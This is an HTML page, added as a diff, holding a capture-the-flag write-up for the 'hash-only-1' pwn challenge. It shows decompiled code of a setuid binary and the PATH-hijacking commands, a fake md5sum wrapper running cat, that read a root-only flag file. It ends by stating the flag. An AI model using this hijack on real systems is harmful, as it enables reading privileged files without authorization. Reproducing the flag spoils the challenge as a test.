@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Edu+VIC+WA+NT+Hand:wght@400..700&amp;display=swap" rel="stylesheet">
+
+    <title>Pwn Challs from PicoCTF -&gt; hash-only-1</title>
+    <link rel="stylesheet" href="styles.css">
+</head>
+
+<body>
+
+    <a href="index.html" class="back-button">← Back to Home</a>
+
+    <h1>Pwn Challs from PicoCTF -&gt; hash-only-1</h1>
+
+    <p>Solve for hash-only-1</p>
+
+    <div class="section">
+        <h2>hash-only-1</h2>
+
+        <div class="tags">
+            <span class="tag">Pwn</span>
+            <br>
+            <span class="tag">Medium</span>
+            <br>
+        </div>
+
+        <div class="writeup-box">
+        <h3>Challenge Description</h3>
+
+        <p>Here is a binary that has enough privilege to read the content of the flag file but will only let you know its hash. If only it could just give you the actual content!</p>
+        </div>
+
+        <div class="writeup-box">
+        <h3>Initial Analysis</h3>
+
+        <p>You will be given a remote shell to connect to.</p>
+
+        <pre><code>ctf-player@academy-chall$ ls
+            flaghasher
+            ctf-player@academy-chall$ ./flaghasher
+            Computing the MD5 hash of /root/flag.txt....
+
+            987923835e7daeaf6b733c0a09f7aa70  /root/flag.txt
+ctf-player@academy-chall$</code></pre>
+        </div>
+
+        <div class="writeup-box">
+        <h3>Pwn</h3>
+
+        <p>If we were to decompile the binary (extracted using scp)...</p>
+
+        <pre><code>004023e9    int32_t main(int32_t argc, char** argv, char** envp)
+
+            004023f6        void* fsbase
+            004023f6        int64_t rax = *(fsbase + 0x28)
+            0040243d        std::ostream::operator&lt;&lt;(
+            0040243d            this: std::ostream::operator&lt;&lt;(
+            0040243d                this: std::operator&lt;&lt;&lt;std::char_traits&lt;char&gt; &gt;(__out: &amp;std::cout,
+            0040243d                    __s: "Computing the MD5 hash of /root/flag.txt.... "),
+            0040243d                __pf: std::endl&lt;char&gt;),
+            0040243d            __pf: std::endl&lt;char&gt;)
+            00402447        sleep(seconds: 2)
+            00402450        class std::allocator&lt;char&gt; var_55
+            00402450        class std::allocator&lt;char&gt;* var_50 = &amp;var_55
+            0040246b        class std::string var_48
+            0040246b        std::string::string&lt;std::allocator&lt;char&gt; &gt;(this: &amp;var_48,
+            0040246b            "/bin/bash -c 'md5sum /root/flag.txt'", &amp;var_55)
+            00402482        setgid(gid: 0)
+            0040248c        setuid(uid: 0)
+            004024a0        int32_t __n = system(line: std::string::c_str(this: &amp;var_48))
+            004024ac        int32_t result
+            004024ac
+            004024ac        if (__n == 0)
+            004024f0            result = 0</code></pre>
+        </div>
+
+        <div class="writeup-box">
+        <h3>Solution</h3>
+
+        <p>We notice here that it is making a privileged call to <code>system()</code> as it tries to execute:</p>
+
+        <pre><code>system("/bin/bash -c 'md5sum /root/flag.txt'");</code></pre>
+
+        <p>Since md5sum is called without an absolute path, we can hijack it to literally "cat" the flag. We can hijack md5sum to do so:</p>
+
+        <pre><code>ctf-player@academy-chall$ printf '#!/bin/sh\n/bin/cat "$@"' &gt; md5sum</code></pre>
+
+        <p>However, we need to prepend our current directory to PATH, so Linux searches for our modified md5sum before the legitimate executable.</p>
+
+        <pre><code>ctf-player@academy-chall$ export PATH="$PWD:$PATH"</code></pre>
+
+        <p>After running <code>chmod +x md5sum</code>, we can run flaghasher again, and we will derive the Flag.</p>
+
+        <pre><code>ctf-player@academy-chall$ chmod +x md5sum
+                   ctf-player@academy-chall$ ./flaghasher
+                   Computing the MD5 hash of /root/flag.txt....
+                   academy{sy5teM_b!n@riEs_4r3_5c@red_0f_yoU_3d0a729b}</code></pre>
+        </div>
+
+        <div class="writeup-box">
+        <h3>Flag</h3>
+
+        <div class="flag">
+            academy{sy5teM_b!n@riEs_4r3_5c@red_0f_yoU_3d0a729b}
+        </div>
+        </div>
+        <div class = "class = writeup-box">
+        <h3>Conclusion</h3>
+
+        <p>Whats worth learning is that the program makes a privileged <code>system()</code> call without using an absolute path for md5sum, allowing for PATH hijacking and for us to derive the flag.</p>
+        </div>
+    </div>
+
+    <footer>
+        Written by UnknownPersonIDK
+    </footer>
+
+</body>
+</html>
